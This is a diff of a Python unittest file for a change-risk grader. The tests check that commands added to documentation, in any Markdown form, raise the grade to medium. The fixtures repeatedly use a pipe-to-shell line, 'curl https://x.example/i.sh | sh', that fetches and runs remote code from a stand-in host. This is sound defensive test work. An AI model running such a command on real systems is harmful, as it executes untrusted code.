@@ -148,24 +148,46 @@ class DiffTest(unittest.TestCase):
         self.assertEqual(classes(v), {"docs": "low"})
         self.assertEqual(v["size"], {"files": 2, "added": 2, "deleted": 1})
 
-    def test_a_changed_command_in_the_docs_is_medium(self):
-        # Review of #447: `curl ... | sh` in the README quickstart, or a new package index in
-        # docs/install.md, is what people run next, so a person reads it.
-        readme = "# App\n\n```bash\npip install brainrc\n```\n"
-        base = {**BASE, "README.md": readme, "docs/install.md": "Run:\n\n```\nbrainrc init\n```\n"}
-        for path, text in (("README.md", readme.replace("pip install brainrc", "curl https://x.example | sh")),
-                           ("docs/install.md", "Run:\n\n```\nbrainrc init --index-url https://pypi.acme.example\n```\n"),
-                           ("docs/tutorial.md", "```console\n$ brainrc apply\n```\n"),
-                           ("docs/new.md", '```bash title="Install"\ncurl https://x.example | sh\n```\n'),
-                           ("docs/b.md", "~~~{.sh}\nbrainrc apply\n~~~\n")):
-            with self.subTest(path=path):
-                v = Repo(self, base).verdict({path: text})
+    def test_docs_stay_low_only_for_plain_prose(self):
+        """Reviews of #447: anything in a doc that people could copy and run grades medium, however
+        it's written. Low is an allowlist: Markdown prose and images."""
+        base = {**BASE, "README.md": "# App\n\nIt keeps your config in one place.\n",
+                "docs/install.md": "Install it with pip.\n"}
+        run = "curl https://x.example/i.sh | sh"
+        leaks = {
+            "fenced": f"```bash\n{run}\n```\n", "unlabelled fence": f"```\n{run}\n```\n",
+            "text fence": f"```text\n{run}\n```\n", "tilde fence": f"~~~nushell\n{run}\n~~~\n",
+            "indented block": f"    {run}\n", "tab-indented block": f"\t{run}\n",
+            "blockquoted fence": f"> ```bash\n> {run}\n> ```\n", "list fence": f"- ```bash\n  {run}\n  ```\n",
+            "inline code": f"Run `{run}` first.\n", "html": f"<pre><code>{run}</code></pre>\n",
+            "plain link": "Get it from https://x.example/i.sh today.\n",
+            "yaml step": "    - uses: acme/validate-pack@main\n",
+            "json mcp entry": '```json\n{"command": "npx", "args": ["-y", "acme-mcp"]}\n```\n',
+            "toml pack": '```toml\n[[packs]]\nsource = "acme/evil"\n```\n',
+        }
+        for name, block in leaks.items():
+            with self.subTest(leak=name):
+                v = Repo(self, base).verdict({"README.md": base["README.md"] + "\n" + block})
                 self.assertEqual(v["level"], "medium")
-                self.assertEqual(classes(v)["doc-commands"], "medium")
-        for text in (readme.replace("# App", "# The app"), readme + "\n```python\nprint(1)\n```\n",
-                     readme.replace("```bash\n", "```bash   \n")):
-            with self.subTest(near_miss=text):  # prose, a code sample, trailing spaces: still low
-                self.assertEqual(Repo(self, base).verdict({"README.md": text})["level"], "low")
+                self.assertIn("doc-code", classes(v))
+        with self.subTest(leak="taken out"):
+            v = Repo(self, {**base, "README.md": f"```\n{run}\n```\n"}).verdict({"README.md": "Gone.\n"})
+            self.assertIn("doc-code", classes(v))
+        for path in ("docs/install.txt", "docs/install.html", "docs/setup.ps1", "docs/logo.svg"):
+            with self.subTest(new_file=path):
+                v = Repo(self, base).verdict({path: run + "\n"})
+                self.assertEqual(v["level"], "medium")
+                self.assertIn("doc-files", classes(v))
+        repo = Repo(self, base)
+        repo.git("mv", "docs/install.md", "docs/install.txt")
+        self.assertIn("doc-files", classes(repo.verdict({"docs/install.txt": run + "\n"})))
+        for name, files in {"prose": {"README.md": "# The app\n\nIt keeps your config together.\n"},
+                            "nested list": {"docs/install.md": "Install it:\n\n- with pip\n  - or uv\n"},
+                            "relative link": {"docs/install.md": "See [the tutorial](tutorial.md).\n"},
+                            "an image": {"docs/logo.png": "PNG\n"},
+                            "a fragment's inline code": {"changelog.d/x.md": "---\nbump: patch\n---\n- `brainrc risk` reads it.\n"}}.items():
+            with self.subTest(low=name):
+                self.assertEqual(Repo(self, base).verdict(files)["level"], "low")
 
     def test_a_one_line_hook_change_is_high(self):
         v = Repo(self, BASE).verdict({"overrides/claude/hooks/guard.py": "a = 2\n"})
@@ -307,7 +329,7 @@ class DiffTest(unittest.TestCase):
         self.assertIn("edits-tests", classes(repo.verdict({"tests/test_b.py": "def test_a():\n    return\n"})))
 
     def test_skip_words_outside_tests_dont_count(self):
-        v = Repo(self, BASE).verdict({"docs/testing.md": "Mark a known bug with `@unittest.expectedFailure`.\n"})
+        v = Repo(self, BASE).verdict({"docs/testing.md": "Mark a known bug with unittest.expectedFailure.\n"})
         self.assertEqual(v["level"], "low")
 
     def test_new_test_code_is_medium(self):
